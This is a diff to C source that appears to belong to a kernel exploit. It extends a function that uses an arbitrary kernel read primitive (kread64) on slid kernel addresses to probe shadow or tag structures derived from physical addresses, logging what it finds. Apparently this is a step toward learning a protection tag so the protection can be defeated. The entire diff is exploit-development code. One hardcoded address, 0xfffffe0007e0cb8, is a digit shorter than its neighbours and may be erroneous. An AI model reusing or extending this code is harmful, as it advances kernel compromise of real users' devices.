@@ -5163,29 +5163,65 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                (unsigned long long)mask330);
         fflush(stdout);
         usleep(30000);
-        uint64_t shVal[2][3] = {{0}};
-        int shRd[2][3] = {{0}};
-        uint64_t shVa[2][3] = {{0}};
+        // Round 2 (#148): byte-per-granule linear from G1 cannot cover
+        // large PAs (span 29MB < pa0>>4), so also probe cellB/base2/
+        // page-indexed families. All reads guarded to the runtime
+        // arena span [cellB, arenaC) from this same boot.
+        uint64_t shVal[2][9] = {{0}};
+        int shRd[2][9] = {{0}};
+        uint64_t shVa[2][9] = {{0}};
+        uint64_t cb8 = sl ? kread64(0xfffffe0007e0cb8ULL + sl) : 0;
+        uint64_t cc0 = sl ? kread64(0xfffffe0007e0cc0ULL + sl) : 0;
+        uint64_t cae0 = sl ? kread64(0xfffffe0007e0cae0ULL + sl) : 0;
+        uint64_t cbd8 = sl ? kread64(0xfffffe0007e0cbd8ULL + sl) : 0;
+        uint64_t end2 = sl ? kread64(0xfffffe0007e0a3d0ULL + sl) : 0;
+        printf("[td] shG3 cb8=%llx cc0=%llx cae0=%llx cbd8=%llx end2=%llx\n",
+               (unsigned long long)cb8, (unsigned long long)cc0,
+               (unsigned long long)cae0, (unsigned long long)cbd8,
+               (unsigned long long)end2);
+        fflush(stdout);
+        usleep(30000);
         BOOL shOk = (G1 >> 48) == 0xffff && (G2 >> 48) == 0xffff &&
-                    G2 > G1 && (G2 - G1) < (128ULL << 30);
+                    G2 > G1 && (G2 - G1) < (128ULL << 30) &&
+                    cellB && arenaC > cellB;
         if (shOk) {
             for (int si = 0; si < 2; si++) {
                 struct IrgSample *sp = &samples[si];
                 if (!sp->plain || !sp->pa) continue;
+                uint64_t pg = sp->pa >> 14;
                 shVa[si][0] = G1 + (sp->pa >> 4);
-                shVa[si][1] = G1 + (sp->pa >> 5);
-                shVa[si][2] = G1 + (sp->pa >> 6);
-                for (int ci = 0; ci < 3; ci++) {
-                    if (shVa[si][ci] >= G1 && shVa[si][ci] < G2) {
-                        shVal[si][ci] = kread64(shVa[si][ci]);
+                shVa[si][1] = G1 + (sp->pa >> 8);
+                shVa[si][2] = cellB + (pg << 4);
+                shVa[si][3] = cellB + (pg << 4) + 8;
+                shVa[si][4] = base2 + (pg << 6);
+                shVa[si][5] = G1 + (pg << 4);
+                shVa[si][6] = G1 + (pg << 6);
+                shVa[si][7] = G1 + (pg << 6) + ((sp->pa >> 4) & 63);
+                shVa[si][8] = G1 + (sp->pa >> 6);
+                for (int ci = 0; ci < 9; ci++) {
+                    uint64_t va = shVa[si][ci];
+                    if (va >= cellB && va + 8 <= arenaC) {
+                        shVal[si][ci] = kread64(va);
                         shRd[si][ci] = 1;
                     }
                     printf("[td] shS s=%d c=%d va=%llx rd=%d val=%llx want=%u pa=%llx\n",
-                           si, ci, (unsigned long long)shVa[si][ci],
+                           si, ci, (unsigned long long)va,
                            shRd[si][ci], (unsigned long long)shVal[si][ci],
                            sp->want, (unsigned long long)sp->pa);
                     fflush(stdout);
                     usleep(30000);
+                }
+                // Window around c0 for byte-context structure.
+                if (shVa[si][0] >= cellB && shVa[si][0] + 8 <= arenaC) {
+                    uint64_t wva[3] = { shVa[si][0] - 8, shVa[si][0], shVa[si][0] + 8 };
+                    for (int wi = 0; wi < 3; wi++) {
+                        uint64_t wv = (wva[wi] >= cellB && wva[wi] + 8 <= arenaC) ? kread64(wva[wi]) : 0;
+                        printf("[td] shW s=%d w=%d va=%llx val=%llx\n",
+                               si, wi - 1, (unsigned long long)wva[wi],
+                               (unsigned long long)wv);
+                        fflush(stdout);
+                        usleep(30000);
+                    }
                 }
             }
         }
@@ -5215,10 +5251,14 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                         fprintf(tf, "shadowB i=%d v=%llx\n", bi,
                                 (unsigned long long)bv);
                     }
+                    fprintf(tf, "shadowG3 cb8=%llx cc0=%llx cae0=%llx cbd8=%llx end2=%llx\n",
+                            (unsigned long long)cb8, (unsigned long long)cc0,
+                            (unsigned long long)cae0, (unsigned long long)cbd8,
+                            (unsigned long long)end2);
                     for (int si = 0; si < 2; si++) {
                         struct IrgSample *sp = &samples[si];
                         if (!sp->plain || !sp->pa) continue;
-                        for (int ci = 0; ci < 3; ci++) {
+                        for (int ci = 0; ci < 9; ci++) {
                             fprintf(tf, "shadowS s=%d c=%d va=%llx rd=%d val=%llx want=%u pa=%llx elem=%llx\n",
                                     si, ci, (unsigned long long)shVa[si][ci],
                                     shRd[si][ci],
